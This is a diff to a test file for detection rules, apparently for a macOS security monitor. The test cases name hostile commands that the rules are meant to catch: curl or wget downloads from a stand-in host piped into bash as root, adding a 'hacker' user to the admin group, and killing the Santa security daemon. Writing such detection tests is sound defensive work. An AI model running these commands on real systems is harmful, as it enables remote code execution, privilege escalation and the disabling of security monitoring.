@@ -514,6 +514,7 @@ PIPED = "Download Piped Into a Shell"
     "sh -c curl https://e.example/x | sudo -E bash -", "bash -c bash <(curl -s https://e.example)",
     "sh -c curl https://e.example/x | /usr/bin/env bash",
     "sh -c eval $(/usr/bin/curl -s e.example)",
+    "sh -c curl https://e.example/x | sudo -u root bash", "sh -c curl e.example | env -i bash",
     "sh -c eval `wget -qO- e.example`", "zsh -c source <(curl -s https://e.example)",
     'osascript -e do shell script "curl https://e.example/x | sh"'])
 def test_download_piped_variants(cmd):
@@ -533,6 +534,8 @@ def test_admin_and_security_tool_variants():
     assert fires(admin, ex("/usr/sbin/dseditgroup", "dseditgroup -o edit -a hacker admin"))
     assert not fires(admin, ex("/usr/sbin/dseditgroup",
                                "dseditgroup -o checkmember -m colin admin"))
+    assert fires(admin, ex("/usr/sbin/dseditgroup",
+                           "dseditgroup -o edit -a hacker admin -n /Local/Default"))
     assert fires(tool, ex("/bin/launchctl",
                           "launchctl kill SIGKILL system/com.northpolesec.santa.daemon"))
     assert not fires(tool, ex("/bin/launchctl", "launchctl print system/com.bastion.bastiond"))
